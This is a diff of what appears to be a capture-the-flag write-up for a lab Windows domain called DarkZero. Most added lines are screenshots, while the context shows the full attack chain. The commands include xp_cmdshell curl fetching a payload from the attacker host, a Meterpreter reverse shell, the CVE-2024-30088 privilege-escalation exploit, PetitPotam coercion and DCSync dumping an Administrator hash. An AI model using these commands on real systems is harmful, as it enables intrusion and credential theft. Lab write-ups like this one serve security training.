@@ -142,6 +142,8 @@ SMB  10.129.110.78  445  DC01  NETLOGON        READ            Logon server shar
 SMB  10.129.110.78  445  DC01  SYSVOL          READ            Logon server share
 ```
 
+![crackmapexec SMB: no interesting shares](/images/writeups/darkzero/1.png)
+
 The password works, but these are only the shares every domain controller has.
 
 ### BloodHound shows a second domain
@@ -175,11 +177,23 @@ INFO: Querying computer: DC01.darkzero.htb
 INFO: Done in 00M 25S
 ```
 
+![bloodhound-python collecting data](/images/writeups/darkzero/2.png)
+
+![JSON files output](/images/writeups/darkzero/3.png)
+
 There is the clock again. Kerberos refuses a login when the two clocks differ by more than five minutes. The tool fell back to NTLM and finished anyway, but I would need Kerberos later, so I set my clock to the time of the target.
 
 ```bash
 sudo ntpdate 10.129.110.78
 ```
+
+I started neo4j, opened BloodHound and imported the JSON files.
+
+![neo4j started](/images/writeups/darkzero/4.png)
+
+![BloodHound login screen](/images/writeups/darkzero/5.png)
+
+![BloodHound import](/images/writeups/darkzero/6.png)
 
 I had hoped for a clear attack path in BloodHound and did not find one. It did give me one clue: a trust with a second domain, `darkzero.ext`.
 
@@ -205,6 +219,8 @@ impacket-mssqlclient 'darkzero.htb/john.w:RFulUtONCOL!@10.129.110.78' -windows-a
 SQL (darkzero\john.w  guest@master)>
 ```
 
+![MSSQL login as john.w](/images/writeups/darkzero/8.png)
+
 I was in, but only as `guest`. I did not know MSSQL well, so I tried `SELECT` queries until one of them returned something useful.
 
 ```sql
@@ -219,12 +235,18 @@ DC01
 DC02.darkzero.ext
 ```
 
+![sys.servers shows DC02.darkzero.ext](/images/writeups/darkzero/9.png)
+
 This is the second domain from BloodHound. DC01 has a **linked server**: a saved connection that lets one SQL Server run queries on another. The `help` command of mssqlclient showed that it has a command for this, `use_link`.
+
+![The help command of mssqlclient, with use_link in the list](/images/writeups/darkzero/10.png)
 
 ```
 SQL (darkzero\john.w  guest@master)> use_link "DC02.darkzero.ext"
 SQL >"DC02.darkzero.ext" (dc01_sql_svc  dbo@master)>
 ```
+
+![Linked to DC02](/images/writeups/darkzero/11.png)
 
 ### Why the link gives me more rights
 
@@ -252,6 +274,8 @@ SQL >"DC02.darkzero.ext" (dc01_sql_svc  dbo@master)> xp_cmdshell curl 10.10.14.1
 [-] ERROR(DC02): Line 1: SQL Server blocked access to procedure 'sys.xp_cmdshell' of component 'xp_cmdshell' because this component is turned off as part of the security configuration for this server. A system administrator can enable the use of 'xp_cmdshell' by using sp_configure. For more information about enabling 'xp_cmdshell', search for 'xp_cmdshell' in SQL Server Books Online.
 ```
 
+![xp_cmdshell blocked](/images/writeups/darkzero/12.png)
+
 The message says how to solve it. `xp_cmdshell` is off by default, and an administrator can turn it on. Through the link I had those rights.
 
 ```sql
@@ -273,6 +297,8 @@ output
 NULL
 ```
 
+![File transferred successfully](/images/writeups/darkzero/13.png)
+
 ### Catch the shell
 
 I started a listener in Metasploit:
@@ -285,6 +311,8 @@ set LPORT 4444
 run
 ```
 
+![msfconsole listener ready](/images/writeups/darkzero/14.png)
+
 And ran the file from the database:
 
 ```sql
@@ -296,6 +324,8 @@ EXEC xp_cmdshell 'C:\Windows\Temp\meterp_x64_tcp.exe';
 [*] Sending stage (203846 bytes) to 10.129.110.78
 [*] Meterpreter session 1 opened (10.10.14.138:4444 -> 10.129.110.78:56576) at 2025-10-10 00:47:05 +0000
 ```
+
+![Meterpreter session opened as svc_sql](/images/writeups/darkzero/15.png)
 
 `getuid` answered `darkzero-ext\svc_sql`. The connection comes from the address of DC01, but I am on DC02. That machine sits on an internal network, and DC01 passes its traffic on.
 
@@ -320,11 +350,15 @@ SeCreateGlobalPrivilege       Create global objects          Enabled
 SeIncreaseWorkingSetPrivilege Increase a process working set Disabled
 ```
 
+![whoami /priv: limited privileges](/images/writeups/darkzero/16.png)
+
 Nothing here helps me. I wanted winPEAS to search for me. My first attempt went wrong: I asked my web server for `winPEAS.exe`, a file that was not there. The upload function of Meterpreter did work.
 
 ```
 (Meterpreter 2)(C:\Users\svc_sql\AppData\local\temp) > upload /home/certifa/Desktop/htb/htb-boxes/DarkZero/winPEASx64.exe
 ```
+
+![winPEAS uploaded](/images/writeups/darkzero/17.png)
 
 ```
 10/09/2025  05:43 PM             7,168 meterp_x64_tcp.exe
@@ -332,7 +366,13 @@ Nothing here helps me. I wanted winPEAS to search for me. My first attempt went 
 10/09/2025  06:28 PM        10,166,784 winPEASx64.exe
 ```
 
+![Confirming winPEAS is in temp folder](/images/writeups/darkzero/18.png)
+
 The file of 335 bytes is what is left of the first attempt: the "404" page of my own web server, saved as a program.
+
+![winPEAS running](/images/writeups/darkzero/19.png)
+
+![winPEAS legend](/images/writeups/darkzero/20.png)
 
 ### The right bug through the wrong clue
 
@@ -344,6 +384,8 @@ Key: *kernel32
 Folder: None (PATH Injection)
 File: kernel32.dll
 ```
+
+![kernel32 flagged by winPEAS](/images/writeups/darkzero/21.png)
 
 I searched for `kernel32` and ended up at a page about **CVE-2024-30088**, a bug in the Windows kernel that gives a normal user SYSTEM. It worked, but looking back, the two have nothing to do with each other. This line is about where Windows loads a library from. It says nothing about a missing kernel patch.
 
@@ -378,9 +420,13 @@ run
 [*] Meterpreter session 2 opened (10.10.14.138:4444 -> 10.129.110.78:56573) at 2025-10-10 01:54:03 +0000
 ```
 
+![CVE-2024-30088 exploit running](/images/writeups/darkzero/22.png)
+
 The exploit depends on timing, so it can fail. Opening a new session and running it again is all that takes.
 
 `whoami` now says `nt authority\system`, and `user.txt` is on the desktop of Administrator.
+
+![user.txt found on Administrator Desktop](/images/writeups/darkzero/23.png)
 
 ---
 
@@ -423,6 +469,8 @@ Rubeus.exe monitor /interval:5 /nowrap
   [...]
 ```
 
+![Rubeus monitoring for TGTs](/images/writeups/darkzero/24.png)
+
 Tickets from DC02 itself and from `svc_sql`, but not from DC01. It had no reason to log in here, so I had to give it one.
 
 ### Force DC01 to log in with PetitPotam
@@ -450,6 +498,8 @@ A moment later Rubeus showed the ticket I was waiting for:
     [...]
 ```
 
+![DC01 TGT captured](/images/writeups/darkzero/25.png)
+
 ### Ask DC01 for the Administrator hash
 
 Rubeus gives the ticket as base64 and Impacket wants another format. I saved it as `ticket.b64` and converted it.
@@ -475,9 +525,15 @@ Administrator:500:aad3b435b51404eeaad3b435b51404ee:5917507bdf2ef2c2b0a869a1cba40
 [*] Cleaning up...
 ```
 
+![Administrator NTLM hash extracted](/images/writeups/darkzero/28.png)
+
 ### The detour I did not need
 
 When I did this box, I took an extra step here. I first dumped the keys of `DC01$`, made a new ticket with them using `ticketer.py` and called that a Golden Ticket. It is not one. A Golden Ticket is signed with the key of `krbtgt`, and I used the key of a computer account.
+
+![secretsdump with the keys of DC01$](/images/writeups/darkzero/26.png)
+
+![ticketer.py saving a ticket for DC01$](/images/writeups/darkzero/27.png)
 
 It was not needed either. That first dump was already a DCSync with the ticket I had caught. I could have asked for Administrator right away.
 
@@ -502,6 +558,8 @@ Mode                LastWriteTime         Length Name
 -ar---       10/15/2025   3:03 PM             34 root.txt
 -ar---       10/15/2025   3:03 PM             34 user.txt
 ```
+
+![root.txt captured as Administrator](/images/writeups/darkzero/root.png)
 
 ---
 
